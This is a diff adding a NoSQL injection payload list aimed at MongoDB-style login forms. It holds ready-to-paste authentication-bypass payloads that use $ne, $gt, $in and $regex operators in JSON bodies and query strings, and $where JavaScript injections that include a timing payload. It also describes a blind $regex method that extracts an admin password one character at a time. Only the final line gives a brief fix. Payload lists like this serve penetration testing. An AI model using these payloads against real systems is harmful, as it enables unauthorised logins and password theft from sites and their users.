@@ -1,0 +1,31 @@
+# NoSQL injection (MongoDB and similar). Try in JSON bodies and query params.
+
+## --- Auth bypass (JSON body) ---
+{"username": {"$ne": null}, "password": {"$ne": null}}
+{"username": {"$ne": "x"}, "password": {"$ne": "x"}}
+{"username": "admin", "password": {"$ne": null}}
+{"username": {"$gt": ""}, "password": {"$gt": ""}}
+{"username": {"$in": ["admin","administrator","root"]}, "password": {"$ne": null}}
+
+## --- Auth bypass (query string / form, operator injection) ---
+username[$ne]=x&password[$ne]=x
+username[$gt]=&password[$gt]=
+username=admin&password[$ne]=x
+username[$regex]=^admin&password[$ne]=x
+
+## --- $where / JS injection (if $where is used) ---
+{"$where": "this.password == this.password"}
+{"$where": "sleep(5000)"}
+'; return true; var x='
+'||'1'=='1
+
+## --- $regex data extraction (blind, char by char) ---
+{"username": "admin", "password": {"$regex": "^a"}}
+{"username": "admin", "password": {"$regex": "^ad"}}
+# increase the prefix while the login succeeds to extract the password.
+
+## --- operator reference ---
+# $ne (not equal), $gt/$lt (greater/less), $in, $nin, $regex, $where, $exists, $or
+
+# Fix: validate types (reject objects where strings are expected), use an ODM with
+# strict schemas, and never build queries from raw user-controlled objects.
